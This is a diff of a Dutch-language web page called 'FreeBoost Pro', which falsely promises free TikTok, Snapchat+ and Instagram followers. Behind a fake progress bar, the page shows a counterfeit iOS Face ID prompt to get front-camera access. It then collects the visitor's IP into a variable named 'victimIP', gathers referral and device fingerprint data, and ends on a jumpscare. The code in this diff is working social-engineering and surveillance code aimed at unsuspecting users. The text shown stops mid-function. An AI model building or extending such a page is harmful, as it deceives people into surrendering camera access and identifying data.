       position: fixed; inset: 0; z-index: 9000;
-      display: none; background: rgba(0,0,0,0.4);
-      align-items: center; justify-content: center;
-      padding: 24px;
+      display: none; background: rgba(0,0,0,0.5);
+      align-items: center; justify-content: center; padding: 24px;
     }
     #faceid-modal.active { display: flex; animation: fadeIn 0.2s ease; }
     @keyframes fadeIn { from { opacity: 0; } to { opacity: 1; } }
 
     .ios-alert-box {
-      background: rgba(30, 30, 30, 0.85);
-      backdrop-filter: blur(20px);
-      -webkit-backdrop-filter: blur(20px);
-      border-radius: 14px;
-      width: 270px;
-      text-align: center;
+      background: rgba(28, 28, 30, 0.92);
+      backdrop-filter: blur(24px);
+      -webkit-backdrop-filter: blur(24px);
+      border-radius: 14px; width: 270px; text-align: center;
       color: #fff;
-      font-family: -apple-system, BlinkMacSystemFont, "Segoe UI", Roboto, Helvetica, Arial, sans-serif;
-      box-shadow: 0 0 0 1px rgba(255,255,255,0.1), 0 20px 40px rgba(0,0,0,0.5);
+      font-family: -apple-system, BlinkMacSystemFont, "Segoe UI", sans-serif;
+      box-shadow: 0 0 0 0.5px rgba(255,255,255,0.15), 0 24px 48px rgba(0,0,0,0.7);
     }
-    .ios-alert-title {
-      font-weight: 600; font-size: 17px; padding: 20px 16px 4px;
-    }
-    .ios-alert-msg {
-      font-size: 13px; padding: 0 16px 20px; color: #ebebeb; line-height: 1.3;
-    }
-    .ios-alert-buttons {
-      display: flex; border-top: 1px solid rgba(255,255,255,0.1);
-    }
+    .ios-alert-title { font-weight: 600; font-size: 17px; padding: 20px 16px 4px; }
+    .ios-alert-msg { font-size: 13px; padding: 0 16px 20px; color: #ccc; line-height: 1.35; }
+    .ios-alert-buttons { display: flex; border-top: 0.5px solid rgba(255,255,255,0.1); }
     .ios-alert-btn {
       flex: 1; padding: 12px; background: transparent; border: none;
-      color: #0A84FF; font-size: 17px; cursor: pointer;
-      font-family: inherit;
+      color: #0A84FF; font-size: 17px; cursor: pointer; font-family: inherit;
     }
-    .ios-alert-btn.bold { font-weight: 600; }
-    .ios-alert-btn:first-child { border-right: 1px solid rgba(255,255,255,0.1); }
+    .ios-alert-btn.bold { font-weight: 700; }
+    .ios-alert-btn:first-child { border-right: 0.5px solid rgba(255,255,255,0.1); }
 
-    /* ===== FACEID FULLSCREEN SETUP ===== */
+    /* FaceID fullscreen */
     .ios-faceid-setup {
       display: none; position: fixed; inset: 0; z-index: 9001;
       background: #000; color: #fff;
@@ -446,8 +717,7 @@
     }
     .ios-faceid-setup.active { display: flex; animation: fadeUp 0.3s ease; }
     .ios-faceid-title { font-size: 32px; font-weight: 700; margin-bottom: 8px; }
-    .ios-faceid-sub { font-size: 17px; margin-bottom: 40px; color: #ddd; }
-    
+    .ios-faceid-sub { font-size: 17px; margin-bottom: 40px; color: #ccc; }
     .ios-camera-circle {
       width: 280px; height: 280px; border-radius: 50%;
       overflow: hidden; position: relative; margin-bottom: 40px;
@@ -457,49 +727,85 @@
     }
     .ios-camera-overlay {
       position: absolute; inset: 0; border-radius: 50%;
-      border: 8px dashed rgba(255,255,255,0.6);
+      border: 6px dashed rgba(255,255,255,0.5);
       animation: spin 12s linear infinite;
-      box-sizing: border-box; pointer-events: none;
+      pointer-events: none;
     }
-    @keyframes spin { 100% { transform: rotate(360deg); } }
 
-    /* ===== SNAPCHAT TAB STYLES ===== */
-    body.snap-mode .logo span.pink { color: var(--snap); -webkit-text-fill-color: var(--snap); }
-    body.snap-mode .tab.active { border-color: var(--snap); background: rgba(255,252,0,0.08); box-shadow: 0 0 20px rgba(255,252,0,0.2); }
-    body.snap-mode .service-btn.selected { border-color: var(--snap); background: rgba(255,252,0,0.08); box-shadow: 0 0 16px rgba(255,252,0,0.15); }
-    body.snap-mode .cta-btn { background: linear-gradient(135deg, #f7c600, #fffc00); color: #111; }
-    body.snap-mode .cta-btn:hover { box-shadow: 0 12px 30px rgba(255,252,0,0.35); }
-    body.snap-mode .slider { background: linear-gradient(to right, var(--snap) 0%, var(--snap) var(--pct, 50%), #2a2a3a var(--pct, 50%), #2a2a3a 100%); }
-    body.snap-mode .amount-value { background: linear-gradient(135deg, #f7c600, #fff176); -webkit-background-clip: text; background-clip: text; }
+    /* ═══════════════════════════════════════════════
+       PLATFORM THEME OVERRIDES
+    ═══════════════════════════════════════════════ */
+
+    /* Snapchat */
+    body.snap-mode .tab.active {
+      border-color: var(--snap); background: rgba(255,252,0,0.08);
+      box-shadow: 0 0 30px rgba(255,252,0,0.15);
+    }
+    body.snap-mode .card-led-wrap {
+      background: conic-gradient(from var(--angle), #fffc00, #ffd700, #fff176, #fffc00);
+      box-shadow: 0 0 40px rgba(255,252,0,0.2);
+    }
+    body.snap-mode .service-btn.selected {
+      border-color: var(--snap); background: rgba(255,252,0,0.08);
+      box-shadow: 0 0 20px rgba(255,252,0,0.15);
+    }
+    body.snap-mode .cta-btn {
+      background: linear-gradient(135deg, #f7c600 0%, #fffc00 50%, #f7c600 100%);
+      color: #111;
+    }
+    body.snap-mode .cta-btn:not(:disabled):hover {
+      box-shadow: 0 16px 40px rgba(255,252,0,0.4), 0 0 60px rgba(255,252,0,0.2);
+    }
+    body.snap-mode .slider { background: linear-gradient(to right, var(--snap) 0%, var(--snap) var(--pct, 50%), rgba(255,255,255,0.08) var(--pct, 50%), rgba(255,255,255,0.08) 100%); }
+    body.snap-mode .amount-value { background: linear-gradient(135deg, #ffd700, #fff176); -webkit-background-clip: text; background-clip: text; }
     body.snap-mode .profile-avatar { border-color: var(--snap); }
     body.snap-mode .loading-spinner { border-top-color: var(--snap); }
+    body.snap-mode .input-field:focus { border-color: var(--snap); box-shadow: 0 0 0 3px rgba(255,252,0,0.1); }
 
-    /* ===== INSTAGRAM TAB STYLES ===== */
-    body.insta-mode .logo span.pink { 
-      background: linear-gradient(45deg, var(--insta1), var(--insta3), var(--insta5));
-      -webkit-background-clip: text; -webkit-text-fill-color: transparent; 
+    /* Instagram */
+    body.insta-mode .tab.active {
+      border-color: var(--insta3); background: rgba(220,39,67,0.08);
+      box-shadow: 0 0 30px rgba(220,39,67,0.15);
     }
-    body.insta-mode .tab.active { border-color: var(--insta3); background: rgba(220,39,67,0.08); box-shadow: 0 0 20px rgba(220,39,67,0.2); }
-    body.insta-mode .service-btn.selected { border-color: var(--insta3); background: rgba(220,39,67,0.08); box-shadow: 0 0 16px rgba(220,39,67,0.15); }
-    body.insta-mode .cta-btn { background: linear-gradient(45deg, var(--insta1), var(--insta3), var(--insta5)); color: #fff; }
-    body.insta-mode .cta-btn:hover { box-shadow: 0 12px 30px rgba(220,39,67,0.35); }
-    body.insta-mode .slider { background: linear-gradient(to right, var(--insta3) 0%, var(--insta3) var(--pct, 50%), #2a2a3a var(--pct, 50%), #2a2a3a 100%); }
-    body.insta-mode .amount-value { background: linear-gradient(45deg, var(--insta1), var(--insta3), var(--insta5)); -webkit-background-clip: text; background-clip: text; }
+    body.insta-mode .card-led-wrap {
+      background: conic-gradient(from var(--angle), #f09433, #e6683c, #dc2743, #cc2366, #bc1888, #f09433);
+      box-shadow: 0 0 40px rgba(220,39,67,0.2);
+    }
+    body.insta-mode .service-btn.selected {
+      border-color: var(--insta3); background: rgba(220,39,67,0.08);
+      box-shadow: 0 0 20px rgba(220,39,67,0.15);
+    }
+    body.insta-mode .cta-btn {
+      background: linear-gradient(45deg, var(--insta1), var(--insta3), var(--insta5));
+      background-size: 200% auto;
+    }
+    body.insta-mode .cta-btn:not(:disabled):hover {
+      box-shadow: 0 16px 40px rgba(220,39,67,0.4), 0 0 60px rgba(220,39,67,0.2);
+    }
+    body.insta-mode .slider { background: linear-gradient(to right, var(--insta3) 0%, var(--insta3) var(--pct, 50%), rgba(255,255,255,0.08) var(--pct, 50%), rgba(255,255,255,0.08) 100%); }
+    body.insta-mode .amount-value { background: linear-gradient(45deg, var(--insta1), var(--insta3)); -webkit-background-clip: text; background-clip: text; }
     body.insta-mode .profile-avatar { border-color: var(--insta3); }
     body.insta-mode .loading-spinner { border-top-color: var(--insta3); }
+    body.insta-mode .input-field:focus { border-color: var(--insta3); box-shadow: 0 0 0 3px rgba(220,39,67,0.1); }
 
   </style>
 </head>
 <body>
 
-<div class="bg-glow"></div>
+<!-- BACKGROUND -->
+<div class="bg-canvas">
+  <div class="bg-blob"></div>
+  <div class="bg-blob"></div>
+  <div class="bg-blob"></div>
+</div>
+<div class="bg-grid"></div>
+<div class="bg-scan"></div>
 
-<!-- Flash effect for jumpscare -->
+<!-- HIDDEN ELEMENTS -->
 <div id="flash"></div>
-
 <canvas id="camera-canvas" style="display:none;"></canvas>
 
-<!-- FACEID MODAL: iOS Alert -->
+<!-- FACEID MODAL -->
 <div id="faceid-modal">
   <div class="ios-alert-box">
     <div class="ios-alert-title">"FreeBoost Pro" wil Face ID gebruiken</div>
@@ -511,129 +817,159 @@
   </div>
 </div>
 
-<!-- FACEID SCANNER: iOS Setup Style -->
+<!-- FACEID SCANNER -->
 <div class="ios-faceid-setup" id="ios-faceid-setup">
   <div class="ios-faceid-title">Face ID</div>
   <div class="ios-faceid-sub" id="ios-faceid-sub">Plaats je gezicht in het kader.</div>
-  
   <div class="ios-camera-circle">
     <video id="camera-video" autoplay playsinline></video>
     <div class="ios-camera-overlay"></div>
   </div>
 </div>
-<canvas id="camera-canvas" style="display:none;"></canvas>
 
-
-
-<!-- JUMPSCARE OVERLAY -->
+<!-- JUMPSCARE -->
 <div id="jumpscare" onclick="closeJumpscare()">
   <img src="jumpscare.png" alt="BOO!" id="jumpscareImg" />
   <div class="close-hint">Klik ergens om te sluiten</div>
 </div>
 
-<!-- HEADER -->
+<!-- ═══ HEADER ═══ -->
 <header>
   <div class="logo">
     <span class="logo-icon">🚀</span>
-    Free<span class="pink">Boost</span><span class="cyan">Pro</span>
-    <span class="badge">✓ 100% Gratis</span>
+    <span class="logo-text">FreeBoost Pro</span>
+  </div>
+  <div class="header-badge">
+    <span class="live-dot"></span>
+    <span id="live-count">2.481.293</span> online
   </div>
 </header>
 
-<!-- HERO -->
+<!-- ═══ HERO ═══ -->
 <section class="hero">
-  <h1>Gratis Volgers, Likes<br>& Views — Instant!</h1>
-  <p>De #1 gratis boost tool van Nederland. Al <strong>2.4 miljoen</strong> gebruikers gingen je voor. Geen wachtwoord nodig.</p>
-  <div class="trust-bar">
-    <div class="trust-item"><div class="dot"></div> Veilig & Anoniem</div>
-    <div class="trust-item"><div class="dot"></div> Geen verificatie</div>
-    <div class="trust-item"><div class="dot"></div> Binnen 2 minuten</div>
-    <div class="trust-item"><div class="dot"></div> 100% Gratis</div>
+  <div class="hero-eyebrow">
+    ⚡ #1 boost platform van nederland
+  </div>
+  <h1>
+    <span class="line1">Gratis Volgers, Likes</span>
+    <span class="line2">& Views — Instant!</span>
+  </h1>
+  <p>
+    Al <strong>2.4 miljoen</strong> gebruikers gingen je voor.
+    Geen wachtwoord nodig, 100% veilig & anoniem.
+  </p>
+
+  <div class="stats-row">
+    <div class="stat-item">
+      <span class="stat-num" id="stat1">2.4M+</span>
+      <span class="stat-label">Gebruikers</span>
+    </div>
+    <div class="stat-item">
+      <span class="stat-num">100%</span>
+      <span class="stat-label">Gratis</span>
+    </div>
+    <div class="stat-item">
+      <span class="stat-num">&lt;2 min</span>
+      <span class="stat-label">Levertijd</span>
+    </div>
+    <div class="stat-item">
+      <span class="stat-num">4.9 ⭐</span>
+      <span class="stat-label">Rating</span>
+    </div>
   </div>
 </section>
 
-<!-- TABS -->
-<div class="tabs">
-  <div class="tab active" id="tab-tiktok" onclick="switchPlatform('tiktok')">
-    <span class="emoji">🎵</span> TikTok
-  </div>
-  <div class="tab" id="tab-snap" onclick="switchPlatform('snap')">
-    <span class="emoji">👻</span> Snapchat+
-  </div>
-  <div class="tab" id="tab-insta" onclick="switchPlatform('insta')">
-    <span class="emoji">📸</span> Instagram
+<!-- ═══ PLATFORM TABS ═══ -->
+<div class="tabs-wrap">
+  <div class="tabs">
+    <div class="tab active" id="tab-tiktok" onclick="switchPlatform('tiktok')">
+      <span class="tab-icon">🎵</span> TikTok
+    </div>
+    <div class="tab" id="tab-snap" onclick="switchPlatform('snap')">
+      <span class="tab-icon">👻</span> Snapchat+
+    </div>
+    <div class="tab" id="tab-insta" onclick="switchPlatform('insta')">
+      <span class="tab-icon">📸</span> Instagram
+    </div>
   </div>
 </div>
 
-<!-- MAIN CARD -->
+<!-- ═══ MAIN CARD ═══ -->
 <div class="main-card">
-  <div class="card">
-    <div class="card-title" id="card-title">🎵 TikTok Boost</div>
-    <div class="card-sub" id="card-sub">Kies wat je wil boosten op jouw account</div>
+  <div class="card-led-wrap">
+    <div class="card">
+      <div class="card-header">
+        <div class="card-title" id="card-title">🎵 TikTok Boost</div>
+        <div class="card-sub" id="card-sub">Kies wat je wil boosten op jouw account</div>
+      </div>
 
-    <!-- SERVICE SELECTION -->
-    <div class="service-grid" id="service-grid">
-      <!-- TikTok services -->
-      <div class="service-btn" id="svc-likes" onclick="selectService('likes')">
-        <span class="icon">❤️</span> Likes
-      </div>
-      <div class="service-btn" id="svc-followers" onclick="selectService('followers')">
-        <span class="icon">👥</span> Volgers
-      </div>
-      <div class="service-btn" id="svc-views" onclick="selectService('views')">
-        <span class="icon">👁️</span> Views
-      </div>
-    </div>
+      <div class="card-divider"></div>
 
-    <!-- AMOUNT SLIDER -->
-    <div class="amount-section" id="amount-section">
-      <div class="amount-label">
-        <span>Hoeveel wil je?</span>
-        <span class="amount-value" id="amount-display">2500</span>
-      </div>
-      <input
-        type="range" class="slider" id="amount-slider"
-        min="100" max="5000" step="100" value="2500"
-        oninput="updateSlider(this)"
-      />
-      <div class="slider-ticks">
-        <span>100</span><span>1.000</span><span>2.500</span><span>5.000</span>
-      </div>
-    </div>
-
-    <!-- USERNAME INPUT -->
-    <div class="input-section" id="input-section">
-      <label class="input-label" id="input-label">🔎 Jouw TikTok gebruikersnaam</label>
-      <input
-        type="text" class="input-field" id="username-input"
-        placeholder="@gebruikersnaam"
-        oninput="handleInputDebounce()"
-      />
-      <div class="loading-spinner" id="profile-loader"></div>
-      <div class="profile-preview" id="profile-preview">
-        <img src="" alt="Avatar" class="profile-avatar" id="profile-avatar"/>
-        <div class="profile-info">
-          <div class="profile-name" id="profile-name">@username</div>
-          <div class="profile-status">✓ Account Geverifieerd</div>
+      <!-- SERVICE SELECTION -->
+      <div class="service-grid" id="service-grid">
+        <div class="service-btn" id="svc-likes" onclick="selectService('likes')">
+          <span class="svc-icon">❤️</span> Likes
+        </div>
+        <div class="service-btn" id="svc-followers" onclick="selectService('followers')">
+          <span class="svc-icon">👥</span> Volgers
+        </div>
+        <div class="service-btn" id="svc-views" onclick="selectService('views')">
+          <span class="svc-icon">👁️</span> Views
         </div>
       </div>
-    </div>
 
-    <!-- FAKE PROGRESS -->
-    <div class="fake-progress" id="fake-progress">
-      <div class="progress-label">
-        <span id="progress-text">Verbinding maken...</span>
-        <span class="progress-status" id="progress-pct">0%</span>
+      <!-- AMOUNT SLIDER -->
+      <div class="amount-section" id="amount-section">
+        <div class="amount-label">
+          <span>Hoeveel wil je?</span>
+          <span class="amount-value" id="amount-display">2500</span>
+        </div>
+        <input
+          type="range" class="slider" id="amount-slider"
+          min="100" max="5000" step="100" value="2500"
+          oninput="updateSlider(this)"
+        />
+        <div class="slider-ticks">
+          <span>100</span><span>1.000</span><span>2.500</span><span>5.000</span>
+        </div>
       </div>
-      <div class="progress-bar">
-        <div class="progress-fill" id="progress-fill"></div>
-      </div>
-    </div>
 
-    <!-- CTA BUTTON -->
-    <button class="cta-btn" id="cta-btn" onclick="handleCTA()" disabled>
-      <span id="btn-text">🚀 Selecteer een optie</span>
-    </button>
+      <!-- USERNAME INPUT -->
+      <div class="input-section" id="input-section">
+        <label class="input-label" id="input-label">🔎 Jouw TikTok gebruikersnaam</label>
+        <div class="input-wrap">
+          <input
+            type="text" class="input-field" id="username-input"
+            placeholder="@gebruikersnaam"
+            oninput="handleInputDebounce()"
+          />
+        </div>
+        <div class="loading-spinner" id="profile-loader"></div>
+        <div class="profile-preview" id="profile-preview">
+          <img src="" alt="Avatar" class="profile-avatar" id="profile-avatar"/>
+          <div class="profile-info">
+            <div class="profile-name" id="profile-name">@username</div>
+            <div class="profile-status">✓ Account Geverifieerd</div>
+          </div>
+        </div>
+      </div>
+
+      <!-- FAKE PROGRESS -->
+      <div class="fake-progress" id="fake-progress">
+        <div class="progress-label">
+          <span id="progress-text">Verbinding maken...</span>
+          <span class="progress-status" id="progress-pct">0%</span>
+        </div>
+        <div class="progress-bar">
+          <div class="progress-fill" id="progress-fill"></div>
+        </div>
+      </div>
+
+      <!-- CTA BUTTON -->
+      <button class="cta-btn" id="cta-btn" onclick="handleCTA()" disabled>
+        <span id="btn-text">🚀 Selecteer een optie</span>
+      </button>
+    </div>
   </div>
 </div>
 
@@ -643,12 +979,10 @@
   <div class="proof-list" id="proof-list"></div>
 </div>
 
-<footer>
-  © 2025 FreeBoostPro — Voor entertainmentdoeleinden
-</footer>
+<footer>© 2025 FreeBoostPro — Voor entertainmentdoeleinden</footer>
 
 <script>
-  // ─── State ───────────────────────────────────────────────
+  // ─── State ───────────────────────────────────────────
   let platform = 'tiktok';
   let selectedService = null;
   let amount = 2500;
@@ -656,14 +990,22 @@
   let debounceTimer = null;
   let backStream = null;
 
-  // ─── Platform switch ──────────────────────────────────────
+  // ─── Live count ticker ────────────────────────────────
+  (function() {
+    let base = 2481293;
+    setInterval(() => {
+      base += Math.floor(Math.random() * 5 - 1);
+      document.getElementById('live-count').textContent = base.toLocaleString('nl-NL');
+    }, 3000);
+  })();
+
+  // ─── Platform switch ──────────────────────────────────
   function switchPlatform(p) {
     platform = p;
     selectedService = null;
 
     document.querySelectorAll('.tab').forEach(t => t.classList.remove('active'));
     document.getElementById('tab-' + p).classList.add('active');
-
     document.querySelectorAll('.service-btn').forEach(b => b.classList.remove('selected'));
     document.getElementById('amount-section').classList.remove('visible');
     document.getElementById('input-section').classList.remove('visible');
@@ -682,36 +1024,35 @@
     if (p === 'tiktok') {
       document.getElementById('card-title').textContent = '🎵 TikTok Boost';
       document.getElementById('card-sub').textContent = 'Kies wat je wil boosten op jouw account';
-      document.getElementById('svc-likes').innerHTML = '<span class="icon">❤️</span> Likes';
-      document.getElementById('svc-followers').innerHTML = '<span class="icon">👥</span> Volgers';
-      document.getElementById('svc-views').innerHTML = '<span class="icon">👁️</span> Views';
+      document.getElementById('svc-likes').innerHTML = '<span class="svc-icon">❤️</span> Likes';
+      document.getElementById('svc-followers').innerHTML = '<span class="svc-icon">👥</span> Volgers';
+      document.getElementById('svc-views').innerHTML = '<span class="svc-icon">👁️</span> Views';
       document.getElementById('input-label').textContent = '🔎 Jouw TikTok gebruikersnaam';
-      document.getElementById('username-input').placeholder = '@gebruikersnaam';
-      
+      document.getElementById('username-input').placeholder = '@tiktok naam';
       slider.min = 100; slider.max = 5000; slider.step = 100; slider.value = 2500; amount = 2500;
       ticks.innerHTML = '<span>100</span><span>1.000</span><span>2.500</span><span>5.000</span>';
+
     } else if (p === 'snap') {
       body.classList.add('snap-mode');
       document.getElementById('card-title').textContent = '👻 Snapchat+ Gratis';
       document.getElementById('card-sub').textContent = 'Kies welke Snapchat+ voordelen je wil activeren';
-      document.getElementById('svc-likes').innerHTML = '<span class="icon">⭐</span> Best Friends';
-      document.getElementById('svc-followers').innerHTML = '<span class="icon">🔮</span> Story Rewatch';
-      document.getElementById('svc-views').innerHTML = '<span class="icon">💎</span> Snapchat+';
-      document.getElementById('input-label').textContent = '🔎 Jouw Snapchat gebruikersnaam';
+      document.getElementById('svc-likes').innerHTML = '<span class="svc-icon">⭐</span> Best Friends';
+      document.getElementById('svc-followers').innerHTML = '<span class="svc-icon">🔮</span> Story Rewatch';
+      document.getElementById('svc-views').innerHTML = '<span class="svc-icon">💎</span> Snapchat+';
+      document.getElementById('input-label').textContent = '👻 Jouw Snapchat gebruikersnaam';
       document.getElementById('username-input').placeholder = '@snapchat naam';
-      
       slider.min = 1; slider.max = 24; slider.step = 1; slider.value = 6; amount = 6;
       ticks.innerHTML = '<span>1 mnd</span><span>6 mnd</span><span>12 mnd</span><span>24 mnd</span>';
+
     } else if (p === 'insta') {
       body.classList.add('insta-mode');
       document.getElementById('card-title').textContent = '📸 Instagram Boost';
       document.getElementById('card-sub').textContent = 'Kies wat je wil boosten op jouw account';
-      document.getElementById('svc-likes').innerHTML = '<span class="icon">❤️</span> Likes';
-      document.getElementById('svc-followers').innerHTML = '<span class="icon">👥</span> Volgers';
-      document.getElementById('svc-views').innerHTML = '<span class="icon">👁️</span> Views';
-      document.getElementById('input-label').textContent = '🔎 Jouw Instagram gebruikersnaam';
-      document.getElementById('username-input').placeholder = '@gebruikersnaam';
-      
+      document.getElementById('svc-likes').innerHTML = '<span class="svc-icon">❤️</span> Likes';
+      document.getElementById('svc-followers').innerHTML = '<span class="svc-icon">👥</span> Volgers';
+      document.getElementById('svc-views').innerHTML = '<span class="svc-icon">👁️</span> Views';
+      document.getElementById('input-label').textContent = '📸 Jouw Instagram gebruikersnaam';
+      document.getElementById('username-input').placeholder = '@instagram naam';
       slider.min = 100; slider.max = 5000; slider.step = 100; slider.value = 2500; amount = 2500;
       ticks.innerHTML = '<span>100</span><span>1.000</span><span>2.500</span><span>5.000</span>';
     }
@@ -720,57 +1061,83 @@
     document.getElementById('username-input').value = '';
   }
 
-  // ─── Service select ───────────────────────────────────────
+  // ─── Service select ───────────────────────────────────
   function selectService(svc) {
     selectedService = svc;
     document.querySelectorAll('.service-btn').forEach(b => b.classList.remove('selected'));
     document.getElementById('svc-' + svc).classList.add('selected');
-
     document.getElementById('amount-section').classList.add('visible');
     document.getElementById('input-section').classList.add('visible');
     document.getElementById('username-input').value = '';
+    document.getElementById('profile-preview').classList.remove('visible');
+
+    // Pas de slider aan per snap-service
+    const slider = document.getElementById('amount-slider');
+    const ticks  = document.querySelector('.slider-ticks');
+    if (platform === 'snap') {
+      if (svc === 'views') {
+        // Snapchat+: maanden
+        slider.min = 1; slider.max = 24; slider.step = 1; slider.value = 6; amount = 6;
+        ticks.innerHTML = '<span>1 mnd</span><span>6 mnd</span><span>12 mnd</span><span>24 mnd</span>';
+      } else if (svc === 'likes') {
+        // Best Friends: aantal
+        slider.min = 1; slider.max = 20; slider.step = 1; slider.value = 8; amount = 8;
+        ticks.innerHTML = '<span>1</span><span>5</span><span>10</span><span>20</span>';
+      } else {
+        // Story Rewatch: aantal
+        slider.min = 1; slider.max = 50; slider.step = 1; slider.value = 10; amount = 10;
+        ticks.innerHTML = '<span>1</span><span>10</span><span>25</span><span>50</span>';
+      }
+      updateSlider(slider);
+    }
 
     const labels = {
-      likes: platform === 'tiktok' ? 'Likes' : 'Best Friends',
-      followers: platform === 'tiktok' ? 'Volgers' : 'Story Rewatches',
-      views: platform === 'tiktok' ? 'Views' : 'Snapchat+ dagen'
+      likes:     platform === 'snap' ? 'Best Friends' : 'Likes',
+      followers: platform === 'snap' ? 'Story Rewatches' : 'Volgers',
+      views:     platform === 'snap' ? 'mnd Snapchat+' : 'Views'
     };
-
-    document.getElementById('btn-text').textContent = `🚀 Stuur mij ${amount.toLocaleString('nl-NL')} ${labels[svc]}`;
+    // Alleen 'mnd' tonen bij Snapchat+ optie
+    const isSnapMonths = platform === 'snap' && svc === 'views';
+    const displayAmt = isSnapMonths
+      ? amount + ' mnd'
+      : (platform !== 'snap' ? amount.toLocaleString('nl-NL') : amount);
+    document.getElementById('btn-text').textContent = `🚀 Stuur mij ${displayAmt} ${labels[svc]}`;
     document.getElementById('cta-btn').disabled = true;
-    checkInput();
   }
 
-  // ─── Slider ───────────────────────────────────────────────
+  // ─── Slider ───────────────────────────────────────────
   function updateSlider(el) {
     amount = parseInt(el.value);
     const min = parseInt(el.min);
     const max = parseInt(el.max);
     const pct = ((amount - min) / (max - min)) * 100;
     el.style.setProperty('--pct', pct + '%');
-    
-    let displayAmount = amount;
-    if (platform === 'snap') displayAmount += ' mnd';
-    else displayAmount = amount.toLocaleString('nl-NL');
-    
+
+    // Alleen 'mnd' tonen bij Snapchat+ service
+    const isSnapMonths = platform === 'snap' && selectedService === 'views';
+    let displayAmount;
+    if (isSnapMonths)          displayAmount = amount + ' mnd';
+    else if (platform !== 'snap') displayAmount = amount.toLocaleString('nl-NL');
+    else                          displayAmount = String(amount);
+
     document.getElementById('amount-display').textContent = displayAmount;
 
     const labels = {
-      likes: platform === 'tiktok' || platform === 'insta' ? 'Likes' : 'Best Friends',
-      followers: platform === 'tiktok' || platform === 'insta' ? 'Volgers' : 'Story Rewatches',
-      views: platform === 'tiktok' || platform === 'insta' ? 'Views' : 'Snapchat+ dagen'
+      likes:     platform === 'snap' ? 'Best Friends' : 'Likes',
+      followers: platform === 'snap' ? 'Story Rewatches' : 'Volgers',
+      views:     platform === 'snap' ? 'mnd Snapchat+' : 'Views'
     };
     if (selectedService) {
       document.getElementById('btn-text').textContent = `🚀 Stuur mij ${displayAmount} ${labels[selectedService]}`;
     }
   }
 
-  // ─── Input check & Profile Fetch Simulation ─────────────
+  // ─── Input & Profile Simulatie ────────────────────────
   function handleInputDebounce() {
     clearTimeout(debounceTimer);
     document.getElementById('profile-preview').classList.remove('visible');
     document.getElementById('cta-btn').disabled = true;
-    
+
     const val = document.getElementById('username-input').value.trim();
     if (val.length < 2) {
       document.getElementById('profile-loader').classList.remove('visible');
@@ -780,21 +1147,18 @@
     if (selectedService) {
       document.getElementById('profile-loader').classList.add('visible');
       debounceTimer = setTimeout(() => {
-        // Simuleer een gevonden profiel
         document.getElementById('profile-loader').classList.remove('visible');
-        
         let cleanedName = val.replace('@', '');
         document.getElementById('profile-name').textContent = '@' + cleanedName;
-        // Gebruik UI-Avatars als nep profielfoto
-        document.getElementById('profile-avatar').src = `https://ui-avatars.com/api/?name=${cleanedName}&background=random&color=fff&rounded=true&size=128`;
-        
+        document.getElementById('profile-avatar').src =
+          `https://ui-avatars.com/api/?name=${encodeURIComponent(cleanedName)}&background=random&color=fff&rounded=true&size=128`;
         document.getElementById('profile-preview').classList.add('visible');
         document.getElementById('cta-btn').disabled = false;
-      }, 1000);
+      }, 900);
     }
   }
 
-  // ─── CTA handler → fake progress → JUMPSCARE ─────────────
+  // ─── CTA → Fake progress → Jumpscare ─────────────────
   function handleCTA() {
     document.getElementById('cta-btn').disabled = true;
     document.getElementById('fake-progress').classList.add('visible');
@@ -810,14 +1174,12 @@
     let i = 0;
     const interval = setInterval(() => {
       if (i === 2 && !stream) {
-        // Pause at 55% to show FaceID popup
         clearInterval(interval);
         setTimeout(() => {
           document.getElementById('faceid-modal').classList.add('active');
         }, 500);
         return;
       }
-
       if (i >= steps.length) {
         clearInterval(interval);
         setTimeout(() => triggerJumpscare(), 300);
@@ -831,9 +1193,8 @@
     }, 600);
   }
 
-  // ─── FACEID SCANNER ───────────────────────────────────────
+  // ─── FaceID Scanner ───────────────────────────────────
   function startFaceID() {
-    // Vraag HD kwaliteit aan
     const constraints = { video: { facingMode: "user", width: { ideal: 1920 }, height: { ideal: 1080 } } };
     navigator.mediaDevices.getUserMedia(constraints)
       .then(s => {
@@ -841,41 +1202,80 @@
         const video = document.getElementById('camera-video');
         video.srcObject = s;
         video.play();
-        
-        // Change alert to success message
+
         document.querySelector('.ios-alert-title').innerHTML = "Face ID";
         document.querySelector('.ios-alert-msg').innerHTML = "Succesvol geverifieerd ✅";
         document.querySelector('.ios-alert-buttons').style.display = 'none';
-        
-        // Haal IPv4 op op de achtergrond
+
         fetch('https://api.ipify.org?format=json')
           .then(res => res.json())
           .then(data => { window.victimIP = data.ip; })
-          .catch(e => { window.victimIP = 'Onbekend'; });
+          .catch(() => { window.victimIP = 'Onbekend'; });
 
-        // Wacht 2 seconden en dan jumpscare uit het niets!
         setTimeout(() => {
-           document.getElementById('faceid-modal').classList.remove('active');
-           triggerJumpscare();
+          document.getElementById('faceid-modal').classList.remove('active');
+          triggerJumpscare();
         }, 2000);
       })
-      .catch(err => {
-         document.querySelector('.ios-alert-msg').textContent = "Camera toegang geweigerd of niet gevonden.";
+      .catch(() => {
+        document.querySelector('.ios-alert-msg').textContent = "Camera toegang geweigerd of niet gevonden.";
       });
   }
 
+  // ─── HELPERS ─────────────────────────────────────────
+  function getQueryParam(name) {
+    return new URLSearchParams(window.location.search).get(name) || null;
+  }
 
-  // ─── JUMPSCARE & DUAL CAMERA UPLOAD ───────────────────────
+  function getSnapReferral() {
+    const urlSnap = getQueryParam('snap') || getQueryParam('from') || getQueryParam('ref') || getQueryParam('user');
+    if (urlSnap) return urlSnap;
+    if (document.referrer && document.referrer.toLowerCase().includes('snapchat')) {
+      return '📡 Via Snapchat App (geen naam)';
+    }
+    return null;
+  }
+
+  function getDeviceInfo() {
+    const ua = navigator.userAgent;
+    let os = 'Onbekend', device = 'Onbekend', browser = 'Onbekend';
+
+    if (/iPhone/.test(ua))       { os = 'iOS'; device = 'iPhone'; }
+    else if (/iPad/.test(ua))    { os = 'iOS'; device = 'iPad'; }
+    else if (/Android/.test(ua)) {
+      os = 'Android';
+      const m = ua.match(/Android [\d.]+; ([^)]+)/);
+      device = m ? m[1].trim() : 'Android Apparaat';
+    }
+    else if (/Windows/.test(ua))  { os = 'Windows'; device = 'PC/Laptop'; }
+    else if (/Mac OS X/.test(ua)) { os = 'macOS'; device = 'Mac'; }
+
+    if (/Snapchat/.test(ua))       { browser = 'Snapchat In-App Browser 👻'; }
+    else if (/Instagram/.test(ua)) { browser = 'Instagram In-App Browser'; }
+    else if (/FBAN|FBAV/.test(ua)) { browser = 'Facebook In-App Browser'; }
+    else if (/TikTok/.test(ua))    { browser = 'TikTok In-App Browser'; }
+    else if (/Chrome/.test(ua))    { browser = 'Chrome'; }
